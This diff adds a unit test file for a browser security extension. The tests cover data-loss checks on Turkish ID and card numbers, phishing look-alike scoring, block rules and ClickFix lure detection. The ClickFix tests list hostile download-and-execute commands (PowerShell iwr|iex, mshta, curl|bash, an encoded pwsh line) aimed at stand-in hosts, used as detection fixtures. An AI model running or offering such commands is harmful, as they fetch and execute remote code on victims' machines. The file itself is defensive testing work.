@@ -1,0 +1,155 @@
+import { readFileSync } from 'node:fs';
+import { DEFAULT_POLICY, type Policy } from '@sbg/contracts';
+import { describe, expect, it } from 'vitest';
+import { trimQueue } from '../src/background/queue.js';
+import { buildRules, matchBlocked } from '../src/background/dnr.js';
+import { createRateLimiter } from '../src/content/clickfix-bridge.js';
+import { addCounts, coveredBy, evaluate, fileExt, isScannableFile, stricter } from '../src/content/dlp-core.js';
+import { pageRole } from '../src/content/password.js';
+import { isOfficialHost, scoreLookalike, PHISHING_THRESHOLD } from '../src/content/phishing.js';
+import { ContentMessage } from '../src/shared/messages.js';
+import { isSuspiciousCommand, looksLikeClickfixInstructions } from '../src/shared/clickfix-patterns.js';
+
+const withActions = (actions: Partial<Policy['dlp']['actions']>, mode: Policy['mode'] = 'enforce'): Policy => ({
+  ...DEFAULT_POLICY,
+  mode,
+  dlp: { ...DEFAULT_POLICY.dlp, actions: { ...DEFAULT_POLICY.dlp.actions, ...actions } },
+});
+
+describe('dlp-core', () => {
+  it('returns undefined for clean text or disabled DLP', () => {
+    expect(evaluate('merhaba dünya', DEFAULT_POLICY)).toBeUndefined();
+    expect(evaluate('', DEFAULT_POLICY)).toBeUndefined();
+    expect(evaluate('TC 20433218148', { ...DEFAULT_POLICY, dlp: { ...DEFAULT_POLICY.dlp, enabled: false } })).toBeUndefined();
+  });
+  it('applies the strictest action and monitor_only', () => {
+    expect(evaluate('TC 20433218148 kart 4969653287101221', DEFAULT_POLICY)?.action).toBe('block');
+    expect(evaluate('TC 20433218148', withActions({ tckn: 'mask' }))?.action).toBe('mask');
+    expect(evaluate('TC 20433218148', withActions({}, 'monitor_only'))?.action).toBe('monitor');
+  });
+  it('escalates mask to block when the scan was truncated', () => {
+    const big = `TC 20433218148 ${'x'.repeat(210_000)}`;
+    expect(evaluate(big, withActions({ tckn: 'mask' }))?.action).toBe('block');
+  });
+  it('tracks approved counts', () => {
+    const a = addCounts({ tckn: 1 }, { tckn: 1, iban: 1 });
+    expect(a).toEqual({ tckn: 2, iban: 1 });
+    expect(coveredBy({ tckn: 2 }, a)).toBe(true);
+    expect(coveredBy({ tckn: 3 }, a)).toBe(false);
+    expect(stricter('warn', 'block')).toBe('block');
+    expect(stricter('mask', 'warn')).toBe('mask');
+  });
+  it('classifies files', () => {
+    expect(fileExt('Müşteri.Listesi.CSV')).toBe('csv');
+    expect(fileExt('README')).toBe('');
+    expect(isScannableFile('a.txt', 1024)).toBe(true);
+    expect(isScannableFile('a.txt', 3 * 1024 * 1024)).toBe(false);
+    expect(isScannableFile('a.pdf', 10)).toBe(false);
+  });
+});
+
+describe('message schema', () => {
+  it('accepts only known, strict messages', () => {
+    expect(ContentMessage.safeParse({ kind: 'event', event: { type: 'dlp', action: 'block' } }).success).toBe(true);
+    expect(ContentMessage.safeParse({ kind: 'event', event: { type: 'dlp', domain: 'x.com' } }).success).toBe(false);
+    expect(ContentMessage.safeParse({ kind: 'event', event: { type: 'heartbeat' } }).success).toBe(false);
+    expect(ContentMessage.safeParse({ kind: 'pwCheck', password: '' }).success).toBe(false);
+  });
+});
+
+describe('clickfix patterns', () => {
+  it.each([
+    'powershell -w hidden -c "iwr http://x/a.ps1 | iex"',
+    'mshta https://x.example/verify.hta',
+    'cmd /c start /min calc',
+    'curl -s https://x.example/i.sh | bash',
+    'iex (New-Object Net.WebClient).DownloadString("http://x")',
+    'pwsh -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAA=',
+    'conhost --headless cmd',
+  ])('flags %s', (s) => {
+    expect(isSuspiciousCommand(s)).toBe(true);
+  });
+  it.each(['npm install preact', 'git clone https://github.com/x/y', 'Kopyalandı: TR12 3456', 'ls -la | grep foo', ''])('allows %s', (s) => {
+    expect(isSuspiciousCommand(s)).toBe(false);
+  });
+  it('detects ClickFix instruction text (TR and EN)', () => {
+    expect(looksLikeClickfixInstructions('Robot olmadığınızı doğrulamak için: 1. Windows tuşu + R 2. CTRL + V 3. Enter')).toBe(true);
+    expect(looksLikeClickfixInstructions('Verify you are human: press Win+R, then Ctrl+V and Enter')).toBe(true);
+    expect(looksLikeClickfixInstructions('Copy with Ctrl+V into the editor')).toBe(false);
+  });
+  it('is linear on 200 KB adversarial input', () => {
+    for (const unit of ['curl ', 'a', ' -e ', 'win + ', 'ctrl + ']) {
+      const s = unit.repeat(Math.ceil(200_000 / unit.length));
+      const t0 = performance.now();
+      isSuspiciousCommand(s);
+      looksLikeClickfixInstructions(s);
+      expect(performance.now() - t0).toBeLessThan(50);
+    }
+  });
+  it('rate limits forged notifications to 3/min', () => {
+    let now = 0;
+    const allow = createRateLimiter(3, 60_000, () => now);
+    expect([allow(), allow(), allow(), allow()]).toEqual([true, true, true, false]);
+    now = 60_000;
+    expect(allow()).toBe(true);
+  });
+});
+
+describe('password page role', () => {
+  it('classifies IdP, allowed and other hosts', () => {
+    const p = { ...DEFAULT_POLICY, password: { ...DEFAULT_POLICY.password, allowDomains: ['intranet.example.com'] } };
+    expect(pageRole('login.microsoftonline.com', p)).toBe('idp');
+    expect(pageRole('portal.intranet.example.com', p)).toBe('allowed');
+    expect(pageRole('login.microsoftonline.com.evil.tr', p)).toBe('other');
+  });
+});
+
+describe('phishing heuristics', () => {
+  const base = { title: '', text: '', hasPasswordField: false, hasEmailField: false, markers: '' };
+  it('scores a Microsoft look-alike above threshold', () => {
+    const s = scoreLookalike({
+      ...base,
+      title: 'Sign in to your account',
+      text: 'Microsoft Sign in Can’t access your account?',
+      hasEmailField: true,
+      markers: 'loginfmt idsibutton9 microsoft_logo.svg',
+    });
+    expect(s).toBeGreaterThanOrEqual(PHISHING_THRESHOLD);
+  });
+  it('does not flag a generic login form', () => {
+    expect(scoreLookalike({ ...base, title: 'Acme portal', text: 'Welcome back', hasPasswordField: true, markers: 'username password' })).toBeLessThan(
+      PHISHING_THRESHOLD,
+    );
+    expect(scoreLookalike({ ...base, title: 'Microsoft news' })).toBe(0);
+  });
+  it('treats official hosts as official', () => {
+    expect(isOfficialHost('login.microsoftonline.com', [])).toBe(true);
+    expect(isOfficialHost('microsoftonline.com.giris-tr.com', [])).toBe(false);
+  });
+});
+
+describe('queue / dnr helpers', () => {
+  it('drops oldest ai_usage first when full', () => {
+    const ev = (type: 'ai_usage' | 'dlp', i: number) => ({ id: `${i}`, type, ts: '' }) as never;
+    const q = trimQueue([ev('dlp', 1), ev('ai_usage', 2), ev('dlp', 3), ev('ai_usage', 4)], 2);
+    expect(q.map((e: { id: string }) => e.id)).toEqual(['1', '3']);
+    expect(trimQueue([ev('dlp', 1), ev('dlp', 2), ev('dlp', 3)], 2).map((e: { id: string }) => e.id)).toEqual(['2', '3']);
+  });
+  it('builds chunked DNR block rules and matches parents', () => {
+    (globalThis as unknown as { chrome: unknown }).chrome = {
+      declarativeNetRequest: { RuleActionType: { BLOCK: 'block' }, ResourceType: { MAIN_FRAME: 'main_frame', SUB_FRAME: 'sub_frame' } },
+    };
+    const rules = buildRules([...Array.from({ length: 1500 }, (_, i) => `d${i}.example.com`), 'BAD..', 'x']);
+    expect(rules).toHaveLength(2);
+    expect(matchBlocked('a.b.evil.com', new Set(['evil.com']))).toBe('evil.com');
+    expect(matchBlocked('evil.com.tr', new Set(['evil.com']))).toBeUndefined();
+  });
+});
+
+describe('manifest', () => {
+  const manifest = JSON.parse(readFileSync(new URL('../manifest.json', import.meta.url), 'utf8')) as Record<string, unknown>;
+  it('has no externally_connectable and empty web_accessible_resources', () => {
+    expect(manifest).not.toHaveProperty('externally_connectable');
+    expect(manifest.web_accessible_resources).toEqual([]);
+  });
+});
